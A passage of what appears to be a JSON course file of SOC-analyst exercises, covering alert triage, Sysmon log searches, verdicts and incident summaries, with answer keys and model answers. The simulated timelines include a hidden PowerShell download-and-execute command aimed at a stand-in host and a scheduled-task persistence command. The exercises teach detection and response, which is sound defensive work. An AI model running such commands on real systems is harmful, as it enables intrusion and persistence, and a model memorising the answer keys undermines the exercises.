+    "why": "At 01:48:20 schtasks.exe created the task SyncHelper to run sync.dll every 30 minutes, so the foothold survives a reboot. That one row is the persistence event. A search for the program alone also returns the inventory agent's schtasks /query at 01:33:20, which only lists tasks, and a search for the word in Detail also returns the console window that schtasks opened. The reg.exe row reads the Run key and writes nothing. rundll32.exe is what the task will run and powershell.exe is the parent that launched it. The 8443 connections are network, not persistence: they stop when the process dies. The next two steps show the eleven events of this chain on their own, without the background rows.",
+    "how": {
+     "work": "At work, an L1 analyst does this after the verdict is already clear: searches the host's events for what the intruder left behind, because that decides what the responders must clean.",
+     "job": "Type a search that returns the one event that shows persistence, and nothing else.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will search one host's events for the single row that shows persistence.\nThis is the Reconstruct stage: you look for what was set up to last, not only for how it began.\nAt the end your search returns that row alone."
+      },
+      {
+       "k": "where",
+       "x": "This is the table your search runs over. Its column names are the field names.\nMost values in `Image` and `Detail` are longer than one word, so a term that must equal the whole value will often return nothing.\nA star at an end of a value matches the rest of it.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read the whole list of five things the sequence should show, in order, and the failure mode after it.",
+       "on": "reading:Step 4 · Reconstruct, 3 minutes"
+      },
+      {
+       "k": "example",
+       "x": "Invented table with the same four fields. `Image:notepad.exe` returns nothing, because every value in that column ends with a process number.\n`Image:notepad*` returns four rows, one for each thing that program did.\nYou read the four, then add a second term with AND to keep the one you were looking for."
+      },
+      {
+       "k": "you",
+       "x": "Decide what kind of row could set something to run again, and search for it.\nRead every row that comes back and ask: does it set something up, or does it only look?\nAdd a term until one row is left, then check your answer."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another host's table with fields `Time`, `Event`, `Image` and `Detail`. Three rows mention the Run key: one sets a value in it and two only read it. Which search returns only the row that sets a value?",
+      "opt": [
+       "Detail:CurrentVersion\\Run",
+       "Detail:*CurrentVersion\\Run* OR Event:\"13 registry value set\"",
+       "Detail:*CurrentVersion\\Run* AND Event:\"13 registry value set\"",
+       "Detail:*CurrentVersion\\Run* AND NOT Event:\"13 registry value set\""
+      ],
+      "key": 2,
+      "yes": "The stars let the key name sit anywhere in the value, and the second term keeps only the row that sets a value. The quotes are needed because the event name has spaces.",
+      "no": "A term without stars must equal the whole value. Then look at how the two terms are joined, and at which rows each join keeps."
+     }
+    }
+   },
+   {
+    "n": 7,
+    "kind": "verdict",
+    "pts": 14,
+    "critical": true,
+    "t": "Loop step 5 on ALR-3202. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the alert describes or the events show.",
+    "o": "ALR-3202 has a verdict, an escalation decision and every technique the rows show.",
+    "help": {
+     "why": "This is the decision the whole loop exists to get right, at any hour, on any title.",
+     "h1": "Follow the chain from the first row to the last and ask whether anything in the notes allows it.",
+     "h3": "Trace parent to child through the table. For each row ask what it shows: how the content arrived, what ran it, what it fetched, where it connected, what it left behind. Check the tenant notes for any approval. Match each technique option to a row before you tick it."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 5 · Decide, 60 seconds",
+      "find": "the verdict table and the sentence on stating confidence"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the parent and command line in each row"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "every bullet"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3202",
+       "title": "Mshta Executing Remote Content",
+       "severity": "High",
+       "time": "2026-08-04T01:47:22Z",
+       "source": "EDR",
+       "host": "FIN-WS-0391",
+       "user": "m.reyes",
+       "tenant": "client-a",
+       "fields": {
+        "process": "mshta.exe (PID 7188)",
+        "parent": "explorer.exe (PID 4210)",
+        "command_line": "mshta.exe hxxps://docs-share[.]example/view.hta"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0391 (10.20.3.91) Sysmon events, 01:46-01:50Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:46:58",
+        "11 file create",
+        "msedge.exe (PID 5902)",
+        "C:\\Users\\m.reyes\\Downloads\\Remittance-Aug.lnk"
+       ],
+       [
+        "01:47:22",
+        "1 process",
+        "mshta.exe (PID 7188)",
+        "parent explorer.exe (PID 4210); mshta.exe hxxps://docs-share[.]example/view.hta"
+       ],
+       [
+        "01:47:25",
+        "22 DNS",
+        "mshta.exe (PID 7188)",
+        "docs-share[.]example resolves to 198.51.100.77"
+       ],
+       [
+        "01:47:26",
+        "3 network",
+        "mshta.exe (PID 7188)",
+        "10.20.3.91:49812 to 198.51.100.77:443"
+       ],
+       [
+        "01:47:31",
+        "1 process",
+        "powershell.exe (PID 7340)",
+        "parent mshta.exe (PID 7188); -nop -w hidden -c \"IEX ((New-Object Net.WebClient).DownloadString('hxxps://docs-share[.]example/s.ps1'))\""
+       ],
+       [
+        "01:47:44",
+        "11 file create",
+        "powershell.exe (PID 7340)",
+        "C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll"
+       ],
+       [
+        "01:47:52",
+        "1 process",
+        "rundll32.exe (PID 7410)",
+        "parent powershell.exe (PID 7340); rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start"
+       ],
+       [
+        "01:48:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49830 to 198.51.100.77:8443"
+       ],
+       [
+        "01:48:20",
+        "1 process",
+        "schtasks.exe (PID 7466)",
+        "parent powershell.exe (PID 7340); schtasks /create /tn \"SyncHelper\" /tr \"rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start\" /sc minute /mo 30"
+       ],
+       [
+        "01:48:40",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49836 to 198.51.100.77:8443"
+       ],
+       [
+        "01:49:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49851 to 198.51.100.77:8443"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "tech_opt": [
+     "T1204.002 Malicious File",
+     "T1218.005 Mshta",
+     "T1059.001 PowerShell",
+     "T1218.011 Rundll32",
+     "T1071.001 Web Protocols",
+     "T1053.005 Scheduled Task",
+     "T1547.001 Registry Run Keys / Startup Folder",
+     "T1003.001 LSASS Memory"
+    ],
+    "ans": {
+     "verdict": "TP",
+     "escalate": true,
+     "techniques": [
+      "T1204.002",
+      "T1218.005",
+      "T1059.001",
+      "T1218.011",
+      "T1071.001",
+      "T1053.005"
+     ]
+    },
+    "why": "A downloaded shortcut led to mshta fetching remote content, which started hidden PowerShell, wrote and loaded sync.dll through rundll32, beaconed to 198.51.100.77 on 8443 and added a scheduled task, all within about a minute. Nothing in the notes authorises any of it. It would change only if the user and the client could show a sanctioned tool that does exactly this, and a download from docs-share.example does not. No Run key was written (the persistence here is a scheduled task) and nothing touched LSASS, so those two techniques stay unticked.",
+    "how": {
+     "work": "At work, an L1 analyst does this when a timeline shows a chain of processes after a download: decides what it is, who must act, and which techniques to hand to the responders.",
+     "job": "Record a verdict, an escalation decision and every technique the alert describes or the rows show.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will decide on this alert: a verdict, whether to escalate, and every technique the rows show.\nYou have already read this timeline closely, so this step is about deciding, and saying how sure you are.\nAt the end the decision is in the table's own words."
+      },
+      {
+       "k": "where",
+       "x": "In the timeline, read each row's parent and its `Detail`, from the first row to the last.\nFor each row, name the technique it shows, or none.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "In the analyst notes, read every bullet.\nSay what each one bears on, and which rows it is about.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read the verdict table and the sentence on stating confidence.\nUse the table's words.",
+       "on": "reading:Step 5 · Decide, 60 seconds"
+      },
+      {
+       "k": "example",
+       "x": "Invented: another client's alert, certutil.exe downloading a file.\nTechniques come from rows: one row shows a download tool, another shows the file written.\nTick a technique only when you can name its row."
+      },
+      {
+       "k": "you",
+       "x": "Go down the timeline and write a technique beside each row that shows one, naming the row.\nAnswer two questions: did the activity the rule describes happen, and does any record approve it? That pair picks the verdict.\nEscalate if someone with more authority must act.\nThen read your list again and strike any technique you cannot point at a row for."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: at 14:05 UTC a scanner at 10.9.8.7 made 600 failed VPN sign-ins in ten minutes. The client signed a written scope for a penetration test this week. It covers the VPN, the address 10.9.8.7 and the hours 14:00 to 18:00 UTC. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "P-401",
+        "title": "Many failed VPN sign-ins from one address",
+        "severity": "Medium",
+        "time": "2026-09-14T14:05:00Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "BTP",
+       "escalate": false
+      },
+      "yes": "The sign-ins really happened and the rule was right to fire. The written scope names this address, this service and these hours, so it was authorised. Real and approved: nothing to hand on.",
+      "no": "Ask two questions: did the sign-ins happen, and does a record approve them? Compare the address, the service and the hours with the scope."
+     }
+    }
+   },
+   {
+    "n": 8,
+    "kind": "write",
+    "pts": 11,
+    "min_words": 60,
+    "t": "Loop step 6, Record, for ALR-3202. Write the five-line summary a stranger could continue from at 03:00: WHAT, WHEN, IMPACT, EVIDENCE, NEXT. Name the host and the user, and begin NEXT with the first containment action.",
+    "o": "A five-line summary stands on its own for a reader with no background.",
+    "help": {
+     "why": "The record is the deliverable. An investigation nobody can pick up later gets redone.",
+     "h1": "Write for a stranger on a later shift who cannot ask you anything.",
+     "h3": "Take the five labels in the order the chapter gives them. Under each, put facts from the table: host, user, times in UTC and local, the chain of processes, the first action you want taken. Then read it back as the stranger would."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 6 · Record, 3 minutes",
+      "find": "the five-line summary block and the stranger test"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "times, images and details from the first row to the last"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3202",
+       "title": "Mshta Executing Remote Content",
+       "severity": "High",
+       "time": "2026-08-04T01:47:22Z",
+       "source": "EDR",
+       "host": "FIN-WS-0391",
+       "user": "m.reyes",
+       "tenant": "client-a",
+       "fields": {
+        "process": "mshta.exe (PID 7188)",
+        "parent": "explorer.exe (PID 4210)",
+        "command_line": "mshta.exe hxxps://docs-share[.]example/view.hta"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0391 (10.20.3.91) Sysmon events, 01:46-01:50Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:46:58",
+        "11 file create",
+        "msedge.exe (PID 5902)",
+        "C:\\Users\\m.reyes\\Downloads\\Remittance-Aug.lnk"
+       ],
+       [
+        "01:47:22",
+        "1 process",
+        "mshta.exe (PID 7188)",
+        "parent explorer.exe (PID 4210); mshta.exe hxxps://docs-share[.]example/view.hta"
+       ],
+       [
+        "01:47:25",
+        "22 DNS",
+        "mshta.exe (PID 7188)",
+        "docs-share[.]example resolves to 198.51.100.77"
+       ],
+       [
+        "01:47:26",
+        "3 network",
+        "mshta.exe (PID 7188)",
+        "10.20.3.91:49812 to 198.51.100.77:443"
+       ],
+       [
+        "01:47:31",
+        "1 process",
+        "powershell.exe (PID 7340)",
+        "parent mshta.exe (PID 7188); -nop -w hidden -c \"IEX ((New-Object Net.WebClient).DownloadString('hxxps://docs-share[.]example/s.ps1'))\""
+       ],
+       [
+        "01:47:44",
+        "11 file create",
+        "powershell.exe (PID 7340)",
+        "C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll"
+       ],
+       [
+        "01:47:52",
+        "1 process",
+        "rundll32.exe (PID 7410)",
+        "parent powershell.exe (PID 7340); rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start"
+       ],
+       [
+        "01:48:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49830 to 198.51.100.77:8443"
+       ],
+       [
+        "01:48:20",
+        "1 process",
+        "schtasks.exe (PID 7466)",
+        "parent powershell.exe (PID 7340); schtasks /create /tn \"SyncHelper\" /tr \"rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start\" /sc minute /mo 30"
+       ],
+       [
+        "01:48:40",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49836 to 198.51.100.77:8443"
+       ],
+       [
+        "01:49:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49851 to 198.51.100.77:8443"
+       ]
+      ]
+     }
+    ],
+    "must": [
+     [
+      "what"
+     ],
+     [
+      "when"
+     ],
+     [
+      "impact"
+     ],
+     [
+      "evidence"
+     ],
+     [
+      "next"
+     ],
+     [
+      "FIN-WS-0391",
+      "WS-0391",
+      "FINWS0391"
+     ],
+     [
+      "m.reyes",
+      "reyes"
+     ],
+     [
+      "isolate",
+      "contain",
+      "isolat",
+      "quarantin",
+      "disconnect",
+      "offline",
+      "off the network",
+      "cut off"
+     ]
+    ],
+    "model": "WHAT: A downloaded shortcut ran mshta, which started hidden PowerShell, loaded sync.dll with rundll32 and set up beaconing and a scheduled task on FIN-WS-0391 (user m.reyes). WHEN: 2026-08-04 01:46-01:49 UTC (04:46-04:49 +03), still beaconing at 01:49. IMPACT: One workstation compromised, persistence installed as task SyncHelper. No lateral movement or credential access seen in the events reviewed. EVIDENCE: Sysmon 1 chain explorer to mshta to powershell to rundll32; DNS and 443 to docs-share[.]example and 8443 to 198.51.100.77; file create sync.dll; schtasks at 01:48:20. NEXT: Isolate FIN-WS-0391 and preserve memory before any reboot, check who else downloaded Remittance-Aug.lnk, reset m.reyes's credentials.",
+    "how": {
+     "work": "At work, an L1 analyst does this before escalating any confirmed incident: writes the five-line summary at the top of the ticket, because it is the only part most readers will read.",
+     "job": "Write the five-line summary of the compromised host, so that a stranger could continue from it at 03:00.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write the five-line summary for alert `ALR-3202`, for a reader who has no background and cannot ask you anything.\nThis is the Record stage, and the summary is the only part most readers read.\nAt the end the reader can pick the investigation up from your five lines."
+      },
+      {
+       "k": "where",
+       "x": "Read the five-line block and the test that comes before it.\nUse its five labels, in its order, one line each.",
+       "on": "reading:Step 6 · Record, 3 minutes"
+      },
+      {
+       "k": "where",
+       "x": "In the alert card, read the host, the user, the process and its parent.\nCopy the host and the user exactly as printed.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented summary for a different alert, line by line.\nFirst: the machine, the user and the thing that ran, in one sentence. Second: the times in UTC with local time beside them.\nThird: how far it got, in one sentence. Fourth: the log names and rows that show it.\nFifth: the first action, with who must approve it if it is not yours to take."
+      },
+      {
+       "k": "you",
+       "x": "Write the five lines in the chapter's order, one line each, and put a label at the start of each.\nWork down the timeline for the times and the images. Use the host and the user as the data prints them, and give times in UTC with the local time beside them.\nStart the last line with the first action you would take on the host, in plain terms."
+      },
+      {
+       "k": "check",
+       "x": "The check reads your summary for the parts the step asks for, and needs 60 words or more. It does not judge whether a stranger could follow it, so test that yourself against the model answer afterwards."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another alert. The log says that at 22:15 local time on the server APP-09, the account ops.lee added the new account svc-fix to the local Administrators group. Which sample sentence would open a summary for a reader with no background?",
+      "opt": [
+       "A new local administrator named ops.lee was created on the server APP-09 at 22:15 local time by the account svc-fix.",
+       "A new local administrator named svc-fix was created on the server APP-09 at 22:15 local time by the account ops.lee.",
+       "An account called svc-fix was added to a privileged group on APP-07 after the usual change window, so the usual checks apply."
+      ],
+      "key": 1,
+      "yes": "It gives the account, the machine, the time and who did it exactly as the log does, so a stranger can carry on. One swaps the two accounts; the other names the wrong server and leans on what is usual.",
+      "no": "Check each sentence against the log line in the question first. Then ask which one a reader at 03:00 could use without a lookup."
+     }
+    }
+   },
+   {
+    "n": 9,
+    "kind": "pick",
+    "pts": 6,
+    "t": "Loop step 2, Corroborate, on ALR-3203. The EDR says Excel started cmd.exe at 02:03:15Z. What does the Sysmon table tell you about that claim?",
+    "o": "You can say what the second source does and does not tell you about the EDR's claim.",
+    "help": {
+     "why": "One source is a claim. The second source either agrees, disagrees or says nothing, and each of those means something different.",
+     "h1": "Find the alert's time in the second source before you read anything else.",
+     "h3": "Take the alert time. Look for it in the Sysmon table and see what the table holds around that moment. Then use the chapter's three-row table of corroboration results to name the case you are in. Ask also whether the proxy would see this kind of activity at all."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 2 · Corroborate, 2 minutes",
+      "find": "the Corroborate section in full"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "every row"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "every line"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3203",
+       "title": "Office Application Spawning Command Shell",
+       "severity": "Medium",
+       "time": "2026-08-04T02:03:15Z",
+       "source": "EDR",
+       "host": "FIN-WS-0603",
+       "user": "a.siddiqui",
+       "tenant": "client-a",
+       "fields": {
+        "process": "cmd.exe (PID 3872)",
+        "parent": "EXCEL.EXE (PID 3516)",
+        "command_line": "cmd.exe /c start /min \\\\fin-fs-01\\shared\\tools\\refresh.bat"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0603 Sysmon events received, 01:40-02:40Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:44:02",
+        "1 process",
+        "EXCEL.EXE (PID 3516)",
+        "parent explorer.exe (PID 2204); opens C:\\Users\\a.siddiqui\\Documents\\Q3-Forecast.xlsm"
+       ],
+       [
+        "01:52:40",
+        "3 network",
+        "EXCEL.EXE (PID 3516)",
+        "10.20.5.33 to fin-fs-01:445"
+       ],
+       [
+        "01:52:41 to 02:31:06",
+        "no events",
+        "none",
+        "No Sysmon events received from this host for 38 minutes"
+       ],
+       [
+        "02:31:07",
+        "4 Sysmon state",
+        "Sysmon",
+        "Sysmon service started"
+       ],
+       [
+        "02:31:40",
+        "3 network",
+        "EXCEL.EXE (PID 3516)",
+        "10.20.5.33 to fin-fs-01:445"
+       ]
+      ]
+     },
+     {
+      "type": "log",
+      "title": "proxy.log, source 10.20.5.33, 01:40-02:40Z",
+      "lines": [
+       "2026-08-04T01:41:20Z 10.20.5.33 GET intranet.client-a.example:443 200",
+       "2026-08-04T01:50:44Z 10.20.5.33 GET intranet.client-a.example:443 200",
+       "2026-08-04T02:34:10Z 10.20.5.33 GET intranet.client-a.example:443 200"
+      ]
+     }
+    ],
+    "opt": [
+     "Sysmon logged no cmd.exe on this host in the hour and the proxy shows nothing unusual, so two sources agree it did not happen",
+     "Sysmon has a 38-minute gap that covers the alert time, so it neither confirms nor clears it and you must find out why",
+     "Sysmon shows EXCEL.EXE (PID 3516) running and reaching fin-fs-01 before and after, so a second source confirms the cmd.exe start",
+     "Sysmon was recording this host throughout and has no cmd.exe event, which contradicts the EDR, so the EDR is the faulty source"
+    ],
+    "ans": 1,
+    "why": "There are no Sysmon events between 01:52:41 and 02:31:06, and the alert is at 02:03:15, so the second source is silent exactly when it was needed. A silent source is not exoneration. The proxy being quiet proves little, because a command on a file share does not touch the proxy. Sysmon was not recording throughout, so its lack of a cmd.exe row contradicts nothing. Seeing the same Excel PID before and after fits the alert, but it does not show cmd.exe starting, so it is not confirmation either.",
+    "how": {
+     "work": "At work, an L1 analyst does this whenever only one tool has reported something: asks a second log source the same question, and works out what its answer, or its lack of one, really means.",
+     "job": "Choose the statement that says what the second source tells you about the first source's claim.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will choose one statement about what the second source does and does not tell you.\nOne source is a claim. A second source can confirm it, contradict it or say nothing.\nAt the end you know which of those you have, and why."
+      },
+      {
+       "k": "where",
+       "x": "In the Sysmon table, read every row: `Time`, `Event`, `Image` and `Detail`.\nSet what it shows beside what the EDR claimed.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read every line of the proxy log, with its time.\nSet each line beside the alert's time and the host's address.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read the Corroborate section from its first line to its last.\nStay with the section as a whole, and not only with one part of it.",
+       "on": "reading:Step 2 · Corroborate, 2 minutes"
+      },
+      {
+       "k": "example",
+       "x": "Invented: the EDR says user t.kane ran a script at 11:50. The firewall log shows a connection from that host at 11:50, under the account j.abbas.\nThe two sources agree on the host and the time. They disagree about who.\nSay which part is confirmed and which part is not."
+      },
+      {
+       "k": "you",
+       "x": "Put the second source beside the first and compare them.\nThen say what the comparison does and does not settle.\nChoose the statement your comparison supports."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another alert. The EDR says the account k.moss opened the payroll share on the file server hr-fs at 16:20:30Z. The file server's own log is below, written in UTC+1 local time. What does it tell you?",
+      "data": {
+       "type": "table",
+       "title": "hr-fs access log, as logged (UTC+1)",
+       "h": [
+        "Time",
+        "Event"
+       ],
+       "r": [
+        [
+         "17:19:50",
+         "k.moss signs in to hr-fs"
+        ],
+        [
+         "17:20:31",
+         "k.moss opens the payroll share"
+        ],
+        [
+         "17:24:12",
+         "k.moss signs out of hr-fs"
+        ]
+       ]
+      },
+      "opt": [
+       "The log says 17:20 and the EDR says 16:20, so the two sources contradict each other about when it happened.",
+       "Converted to UTC the log gives 16:20:31, the same account and share within a second, so the claim is corroborated.",
+       "A log that names only k.moss and a share cannot say anything about whether the payroll share was opened.",
+       "Times given to the second show that the person who opened the share was the real owner of k.moss."
+      ],
+      "key": 1,
+      "yes": "The log is in UTC+1, so 17:20:31 is 16:20:31 UTC: the same account and share, within a second of the EDR's time. It still says nothing about whether the access was approved.",
+      "no": "Convert the log's times to UTC before you compare them. Then compare the account, the share and the time. What matches, and what does the log leave unsaid?"
+     }
+    }
+   },
+   {
+    "n": 10,
+    "kind": "verdict",
+    "pts": 13,
+    "t": "Loop step 5 on ALR-3203. Your timer shows 0:00 left. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the alert describes or the events show.",
+    "o": "ALR-3203 has a verdict that matches what its sources can support, an escalation decision and its technique.",
+    "help": {
+     "why": "With the budget spent, the professional answer is the one the evidence supports, stated plainly, not a guess written as certainty.",
+     "h1": "List what you know, what you cannot know, and why you cannot know it.",
+     "h3": "For each source (the EDR, Sysmon, the proxy, the 30-day table and the tenant notes), say what it shows and what it cannot show. Then read all four rows of the verdict table and choose the one whose meaning fits."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 5 · Decide, 60 seconds",
+      "find": "the verdict table"
+     },
+     {
+      "k": "data",
+      "block": 3,
+      "find": "every column"
+     },
+     {
+      "k": "data",
+      "block": 4,
+      "find": "every bullet"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3203",
+       "title": "Office Application Spawning Command Shell",
+       "severity": "Medium",
+       "time": "2026-08-04T02:03:15Z",
+       "source": "EDR",
+       "host": "FIN-WS-0603",
+       "user": "a.siddiqui",
+       "tenant": "client-a",
+       "fields": {
+        "process": "cmd.exe (PID 3872)",
+        "parent": "EXCEL.EXE (PID 3516)",
+        "command_line": "cmd.exe /c start /min \\\\fin-fs-01\\shared\\tools\\refresh.bat"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0603 Sysmon events received, 01:40-02:40Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:44:02",
+        "1 process",
+        "EXCEL.EXE (PID 3516)",
+        "parent explorer.exe (PID 2204); opens C:\\Users\\a.siddiqui\\Documents\\Q3-Forecast.xlsm"
+       ],
+       [
+        "01:52:40",
+        "3 network",
+        "EXCEL.EXE (PID 3516)",
+        "10.20.5.33 to fin-fs-01:445"
+       ],
+       [
+        "01:52:41 to 02:31:06",
+        "no events",
+        "none",
+        "No Sysmon events received from this host for 38 minutes"
+       ],
+       [
+        "02:31:07",
+        "4 Sysmon state",
+        "Sysmon",
+        "Sysmon service started"
+       ],
+       [
+        "02:31:40",
+        "3 network",
+        "EXCEL.EXE (PID 3516)",
+        "10.20.5.33 to fin-fs-01:445"
+       ]
+      ]
+     },
+     {
+      "type": "log",
+      "title": "proxy.log, source 10.20.5.33, 01:40-02:40Z",
+      "lines": [
+       "2026-08-04T01:41:20Z 10.20.5.33 GET intranet.client-a.example:443 200",
+       "2026-08-04T01:50:44Z 10.20.5.33 GET intranet.client-a.example:443 200",
+       "2026-08-04T02:34:10Z 10.20.5.33 GET intranet.client-a.example:443 200"
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Excel starting cmd.exe, Client A, last 30 days",
+      "h": [
+       "Date (UTC)",
+       "Host",
+       "Local time",
+       "Command line"
+      ],
+      "r": [
+       [
+        "2026-07-14",
+        "FIN-WS-0603",
+        "11:20",
+        "cmd.exe /c start /min \\\\fin-fs-01\\shared\\tools\\refresh.bat"
+       ],
+       [
+        "2026-07-21",
+        "FIN-WS-0188",
+        "14:05",
+        "cmd.exe /c start /min \\\\fin-fs-01\\shared\\tools\\refresh.bat"
+       ],
+       [
+        "2026-07-28",
+        "FIN-WS-0603",
+        "10:42",
+        "cmd.exe /c start /min \\\\fin-fs-01\\shared\\tools\\refresh.bat"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "tech_opt": [
+     "T1059.003 Windows Command Shell",
+     "T1059.001 PowerShell",
+     "T1204.002 Malicious File",
+     "T1053.005 Scheduled Task",
+     "T1071.001 Web Protocols",
+     "T1547.001 Registry Run Keys / Startup Folder"
+    ],
+    "ans": {
+     "verdict": "IND",
+     "escalate": true,
+     "techniques": [
+      "T1059.003"
+     ]
+    },
+    "why": "Only the EDR saw Excel start cmd.exe, and Sysmon is silent for 38 minutes around it. The same command ran on this host and one other in July, but those were in working hours, and this one was at 05:03 local. Nobody can say whether refresh.bat was changed, because the share has no auditing. The evidence runs out, so this is indeterminate and goes up with a question: what did refresh.bat contain at 02:03Z? It would change if file history, EDR telemetry or the user confirmed what the script did. It is not a benign true positive: the script has no change record, and nobody can show tonight's run was the usual script. It is not a true positive either: nothing shows harm. Closing it on the July runs would be guessing.",
+    "how": {
+     "work": "At work, an L1 analyst does this when the time budget is spent and the sources fall short: records the verdict the evidence can carry and says what is still unknown.",
+     "job": "Record a verdict, an escalation decision and the technique, in words the sources can support.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will decide on this alert with your timer at 0:00: a verdict, whether to escalate, and the technique.\nThe verdict has to be one you can back with rows and notes, however much time is left.\nAt the end each part of your decision points at a row or a note."
+      },
+      {
+       "k": "where",
+       "x": "In the 30-day table, read `Date (UTC)`, `Local time` and `Command line` on every row.\nCompare each row with the alert, column by column.",
+       "on": "data:3"
+      },
+      {
+       "k": "where",
+       "x": "In the analyst notes, read every line.\nMark the ones that bear on this alert, and say what each one bears on.",
+       "on": "data:4"
+      },
+      {
+       "k": "where",
+       "x": "Read all four rows of the verdict table.\nEach verdict has a condition. Check yours against the evidence.",
+       "on": "reading:Step 5 · Decide, 60 seconds"
+      },
+      {
+       "k": "example",
+       "x": "Invented: another client's alert, psexec.exe run from a jump host.\nYou write the four verdicts and, beside each, the one thing that must be true for it.\nFor 'real attack' that is a row showing a step an attacker would take. Then you look for that row in the data."
+      },
+      {
+       "k": "you",
